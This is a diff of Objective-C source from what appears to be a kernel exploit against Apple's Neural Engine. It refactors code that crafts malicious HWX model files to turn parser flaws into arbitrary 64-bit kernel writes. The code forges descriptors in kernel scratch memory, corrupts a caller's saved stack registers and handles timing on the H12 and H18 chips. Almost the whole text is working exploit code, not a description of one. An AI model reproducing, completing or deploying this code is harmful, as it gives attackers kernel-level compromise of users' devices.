@@ -6,7 +6,7 @@
 // The zero carrier clears one aligned 8-byte kernel word. H18 then restores
 // its saved parser register through a small scratch procedure before the model
 // exits. Every offset below is a byte offset in the verified HWX template or
-// the profile-owned 0x3000-byte kernel scratch range.
+// the target-owned 0x3000-byte kernel scratch range.
 static const uint64_t kZeroRedirectProcedureOffset = 0x2500ULL;
 static const uint64_t kZeroRedirectVectorOffset = 0x2620ULL;
 static const uint64_t kZeroRedirectDescriptorOffset = 0x2640ULL;
@@ -32,13 +32,13 @@ static const uint64_t kExactLogBufferOffset = 0x29d0ULL;
 static const uint64_t kExactLogRecordSize = 0x30ULL;
 static const uint64_t kExactScratchEndOffset = 0x2fe8ULL;
 
-static BOOL UsesComposedExactWrite(const KRWTargetProfile *profile) {
-    return profile && profile->transientZeroWrite;
+static BOOL UsesComposedExactWrite(const KRWTarget *target) {
+    return target && target->transientZeroWrite;
 }
 
-static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
-    return profile &&
-        profile->readCarrierKind == KRWReadCarrierNativeH12;
+static BOOL UsesH12NativeReadCarrier(const KRWTarget *target) {
+    return target &&
+        target->readCarrierKind == KRWReadCarrierNativeH12;
 }
 
 @interface KRWContext (ANEWritePrivate)
@@ -103,7 +103,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
 }
 
 - (BOOL)prepareZeroRedirectScratchWithError:(NSError **)error {
-    if (_profile->zeroMapCount != 2 || _zeroRedirectScratchReady) return YES;
+    if (_target.zeroMapCount != 2 || _zeroRedirectScratchReady) return YES;
 
     uint64_t procedure = 0;
     uint64_t vector = 0;
@@ -115,7 +115,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
                                kZeroRedirectVectorOffset, &vector) ||
         __builtin_add_overflow(self.scratchAddress,
                                kZeroRedirectDescriptorOffset, &descriptor) ||
-        __builtin_add_overflow(self.scratchAddress, _profile->scratchSize,
+        __builtin_add_overflow(self.scratchAddress, _target.scratchSize,
                                &scratchEnd) ||
         procedure + 0x110 > vector || vector + 8 > descriptor ||
         descriptor + 0x78 > scratchEnd ||
@@ -171,15 +171,15 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
                   error:(NSError **)error {
     if (loadResult) *loadResult = nil;
     if (![self validateAlignedWriteAddress:address error:error]) return NO;
-    if (_profile->zeroMapCount == 2 &&
+    if (_target.zeroMapCount == 2 &&
         ![self prepareZeroRedirectScratchWithError:error]) return NO;
-    if (_zeroTemplate.length != _profile->zeroTemplateSize ||
+    if (_zeroTemplate.length != _target.zeroTemplateSize ||
         !_zeroMapLayoutReady ||
-        _zeroMapLayout.pairCount != _profile->zeroMapCount ||
-        _profile->zeroMapCount == 0 || _profile->zeroMapCount > 2) {
+        _zeroMapLayout.pairCount != _target.zeroMapCount ||
+        _target.zeroMapCount == 0 || _target.zeroMapCount > 2) {
         return [self fail:@"zero64 template scalar mismatch" code:23 error:error];
     }
-    for (uint32_t i = 0; i < _profile->zeroMapCount; ++i) {
+    for (uint32_t i = 0; i < _target.zeroMapCount; ++i) {
         NSUInteger low = _zeroMapLayout.lowMapFileOffsets[i];
         NSUInteger high = _zeroMapLayout.highMapFileOffsets[i];
         if (KRWRead32(_zeroTemplate, low + 0x34) != 0x00080002 ||
@@ -192,7 +192,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
                               code:23 error:error];
         }
     }
-    if (_profile->zeroMapCount == 2) {
+    if (_target.zeroMapCount == 2) {
         for (NSUInteger i = 0; i < 2; ++i) {
             NSUInteger descriptor = _zeroMapLayout.descriptorFileOffsets[i];
             if (KRWRead32(_zeroTemplate, descriptor + 0x24) != 4 ||
@@ -223,7 +223,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
         return [self fail:@"zero64 target overflow" code:24 error:error];
     }
     NSMutableData *model = [_zeroTemplate mutableCopy];
-    if (_profile->zeroMapCount == 2) {
+    if (_target.zeroMapCount == 2) {
         const uint64_t redirect = self.scratchAddress +
             kZeroRedirectProcedureOffset;
         for (NSUInteger i = 0; i < 2; ++i) {
@@ -238,7 +238,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
             }
         }
     }
-    for (uint32_t i = 0; i < _profile->zeroMapCount; ++i) {
+    for (uint32_t i = 0; i < _target.zeroMapCount; ++i) {
         if (!KRWWrite32(model,
                         _zeroMapLayout.lowMapFileOffsets[i] + 0x9c,
                         (uint32_t)encoded) ||
@@ -256,8 +256,8 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
     // returns a live program after processing the malicious PlanarMap pair.
     // Pin that completion shape as tightly as the legacy post-store reject:
     // the exact H12 carrier has eight inputs and one output.
-    BOOL h12Completed = _profile->hwxCPUSubtype == 3 &&
-        _profile->zeroMapCount == 1 && !result.exceptionRaised &&
+    BOOL h12Completed = _target.hwxCPUSubtype == 3 &&
+        _target.zeroMapCount == 1 && !result.exceptionRaised &&
         result.loaded && result.programHandle != 0 &&
         result.numInputs == 8 && result.numOutputs == 1 && !result.loadError;
     if (!h12Completed &&
@@ -279,11 +279,11 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
                        error:(NSError **)error {
     if (loadResult) *loadResult = nil;
     if (![self validateMaxWriteAddress:address error:error]) return NO;
-    if (_profile->writeLowPlane == 0 || _profile->writeHighPlane == 0) {
+    if (_target.writeLowPlane == 0 || _target.writeHighPlane == 0) {
         return [self fail:@"write carrier is not pinned for this build"
                          code:26 error:error];
     }
-    if (_writeTemplate.length != _profile->writeTemplateSize ||
+    if (_writeTemplate.length != _target.writeTemplateSize ||
         !_maximumWriteLayoutReady) {
         return [self fail:@"write64_max template scalar mismatch" code:26 error:error];
     }
@@ -302,9 +302,9 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
         _maximumWriteLayout.targetMapFileOffsets[1];
     const NSUInteger valueOffset =
         _maximumWriteLayout.valueLowFileOffsets[0];
-    if (!KRWWrite32(model, lowMap + 0x64, _profile->writeLowPlane) ||
+    if (!KRWWrite32(model, lowMap + 0x64, _target.writeLowPlane) ||
         !KRWWrite32(model, lowMap + 0x9c, (uint32_t)address) ||
-        !KRWWrite32(model, highMap + 0x64, _profile->writeHighPlane) ||
+        !KRWWrite32(model, highMap + 0x64, _target.writeHighPlane) ||
         !KRWWrite32(model, highMap + 0x9c,
                     (uint32_t)(address >> 32)) ||
         !KRWWrite32(model, valueOffset, (uint32_t)value) ||
@@ -317,7 +317,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
         operation:KRWModelOperationMaximum
         error:error];
     if (!result) return [self fail:@"write64_max transport failure" code:27 error:error];
-    BOOL h18Completed = _profile->zeroMapCount == 2 &&
+    BOOL h18Completed = _target.zeroMapCount == 2 &&
         !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
         result.numInputs == 7 && result.numOutputs == 1;
     if (!h18Completed &&
@@ -368,7 +368,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
     uint64_t bindSentinelDescriptor = 0;
     uint64_t bindSentinelMetadata = 0;
     uint64_t bindSentinelMetadataEnd = 0;
-    if (__builtin_add_overflow(self.scratchAddress, _profile->scratchSize,
+    if (__builtin_add_overflow(self.scratchAddress, _target.scratchSize,
                                &scratchEnd) ||
         __builtin_add_overflow(self.scratchAddress, kExactScratchEndOffset,
                                &exactEnd) ||
@@ -392,7 +392,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
                                &bindSentinelMetadata) ||
         __builtin_add_overflow(bindSentinelMetadata, 0x58,
                                &bindSentinelMetadataEnd) ||
-        __builtin_add_overflow(_profile->traceRingCounter, self.slide,
+        __builtin_add_overflow(_target.traceRingCounter, self.slide,
                                &traceCounter) ||
         exactEnd > scratchEnd ||
         descriptorVectorStart < self.scratchAddress ||
@@ -425,7 +425,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
     const uint64_t logRecordCapacity = 1;
     const uint64_t logBufferEnd =
         logBuffer + logRecordCapacity * kExactLogRecordSize;
-    const BOOL h12NaturalZero = UsesH12NativeReadCarrier(_profile);
+    const BOOL h12NaturalZero = UsesH12NativeReadCarrier(&_target);
 
     typedef struct {
         uint64_t address;
@@ -518,32 +518,30 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
     EXACT_SCRATCH_WRITE(logVector + 0x38, 0);
     EXACT_SCRATCH_WRITE(logVector + 0x40, 0);
     EXACT_SCRATCH_WRITE(logVector + 0x48, 0x3f800000ULL);
-    if (_profile->exactBindVectorOffset != 0) {
-        for (NSUInteger i = 1; i < kExactBindVectorCapacity; ++i) {
-            EXACT_SCRATCH_WRITE(descriptorVector + i * sizeof(uint64_t),
-                                descriptor);
-        }
-        for (NSUInteger i = 0; i < kExactBindVectorCapacity; ++i) {
-            EXACT_SCRATCH_WRITE(
-                bindDescriptorVector + i * sizeof(uint64_t), bindDescriptor);
-        }
-        EXACT_SCRATCH_WRITE(procedure + _profile->exactBindVectorOffset,
-                            bindDescriptorVector);
-        EXACT_SCRATCH_WRITE(procedure + _profile->exactBindVectorOffset + 8,
-                            bindDescriptorVector +
-                                kExactBindVectorCapacity * sizeof(uint64_t));
-        EXACT_SCRATCH_WRITE(bindDescriptor + 0x30, 2ULL << 16);
-        EXACT_SCRATCH_WRITE(bindDescriptor + 0x38, 0);
-        EXACT_SCRATCH_WRITE(bindDescriptor + 0x48, bindMetadata);
-        EXACT_SCRATCH_WRITE(bindDescriptor + 0x60, 0);
-        // The exact-write controls mirror the value at +0x70 before launch.
-        EXACT_SCRATCH_WRITE(bindDescriptor + 0x70, 0);
-        // Type 10 takes H18's bounded skip route.  Type 9 enters a distinct
-        // helper and must remain exclusive to the exact-output descriptor.
-        EXACT_SCRATCH_WRITE(bindMetadata + 0x08, 10);
-        EXACT_SCRATCH_WRITE(bindMetadata + 0x48, 0);
-        EXACT_SCRATCH_WRITE(bindMetadata + 0x50, 0);
+    for (NSUInteger i = 1; i < kExactBindVectorCapacity; ++i) {
+        EXACT_SCRATCH_WRITE(descriptorVector + i * sizeof(uint64_t),
+                            descriptor);
     }
+    for (NSUInteger i = 0; i < kExactBindVectorCapacity; ++i) {
+        EXACT_SCRATCH_WRITE(
+            bindDescriptorVector + i * sizeof(uint64_t), bindDescriptor);
+    }
+    EXACT_SCRATCH_WRITE(procedure + KRWExactBindVectorOffset,
+                        bindDescriptorVector);
+    EXACT_SCRATCH_WRITE(procedure + KRWExactBindVectorOffset + 8,
+                        bindDescriptorVector +
+                            kExactBindVectorCapacity * sizeof(uint64_t));
+    EXACT_SCRATCH_WRITE(bindDescriptor + 0x30, 2ULL << 16);
+    EXACT_SCRATCH_WRITE(bindDescriptor + 0x38, 0);
+    EXACT_SCRATCH_WRITE(bindDescriptor + 0x48, bindMetadata);
+    EXACT_SCRATCH_WRITE(bindDescriptor + 0x60, 0);
+    // The exact-write controls mirror the value at +0x70 before launch.
+    EXACT_SCRATCH_WRITE(bindDescriptor + 0x70, 0);
+    // Type 10 takes H18's bounded skip route. Type 9 enters a distinct helper
+    // and must remain exclusive to the exact-output descriptor.
+    EXACT_SCRATCH_WRITE(bindMetadata + 0x08, 10);
+    EXACT_SCRATCH_WRITE(bindMetadata + 0x48, 0);
+    EXACT_SCRATCH_WRITE(bindMetadata + 0x50, 0);
     EXACT_SCRATCH_WRITE(context + 0x28, 0x40000);
 #undef EXACT_SCRATCH_WRITE
 
@@ -629,8 +627,8 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
         return [self fail:@"write64_exact target window overflow"
                          code:29 error:error];
     }
-    const BOOL h12DirectZero = UsesH12NativeReadCarrier(_profile) && value == 0;
-    if (UsesComposedExactWrite(_profile) && !h12DirectZero) {
+    const BOOL h12DirectZero = UsesH12NativeReadCarrier(&_target) && value == 0;
+    if (UsesComposedExactWrite(&_target) && !h12DirectZero) {
         // Clear the target first so the unsigned-max carrier produces the
         // requested value exactly. UINT64_MAX needs no destructive clear.
         const BOOL transientTargetZero = value != UINT64_MAX;
@@ -641,7 +639,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
         // H18 loadModelData can return before the final mapped store is
         // visible. Its hardware-bounded completion window does not apply to
         // the synchronous H12 post-store reject.
-        if (_profile->zeroMapCount == 2) {
+        if (_target.zeroMapCount == 2) {
             usleep(1200 * 1000);
         }
         return YES;
@@ -666,7 +664,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
     const uint64_t logVector = base + kExactLogVectorOffset;
     const uint64_t logBuffer = base + kExactLogBufferOffset;
     uint64_t traceCounter = 0;
-    if (__builtin_add_overflow(_profile->traceRingCounter, self.slide,
+    if (__builtin_add_overflow(_target.traceRingCounter, self.slide,
                                &traceCounter) ||
         !KRWIsCanonicalKernelAddress(traceCounter) ||
         (!h12DirectZero &&
@@ -702,9 +700,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
     if (!h12DirectZero) {
         EXACT_CONTROL(context + 0xd0, value);
         EXACT_CONTROL(descriptor + 0x70, value);
-        if (_profile->exactBindVectorOffset != 0) {
-            EXACT_CONTROL(bindDescriptor + 0x70, value);
-        }
+        EXACT_CONTROL(bindDescriptor + 0x70, value);
     }
         // ca9afc treats +0x118/+0x120 as a contiguous output range and
         // ca9b14 stores directly at begin[index], not through an element.
@@ -738,11 +734,11 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
     // carrier started, so d395a8 treated it as full and attempted to free the
     // forged end pointer.  Let every control store, especially logVector+0x10,
     // become visible before consuming the graph.
-    if (_profile->zeroMapCount == 2) {
+    if (_target.zeroMapCount == 2) {
         usleep(1200 * 1000);
     }
 
-    if (_exactWriteTemplate.length != _profile->exactWriteTemplateSize ||
+    if (_exactWriteTemplate.length != _target.exactWriteTemplateSize ||
         !_exactWriteLayoutReady) {
         _exactScratchReady = NO;
         return [self fail:@"write64_exact template scalar mismatch"
@@ -753,7 +749,7 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
     // H18 reloads it from main-sp+0xd8.  Each output plane advances four
     // bytes, so the persistent caller-stack overwrite moves back two planes
     // on H18.  The callee-saved x22/x19 lanes remain 97/98 and 103/104.
-    const BOOL h18ExactLayout = _profile->zeroMapCount == 2;
+    const BOOL h18ExactLayout = _target.zeroMapCount == 2;
     const uint32_t callerProcedureLowPlane = h18ExactLayout ? 163 : 165;
     const uint32_t callerProcedureHighPlane =
         callerProcedureLowPlane + 1;
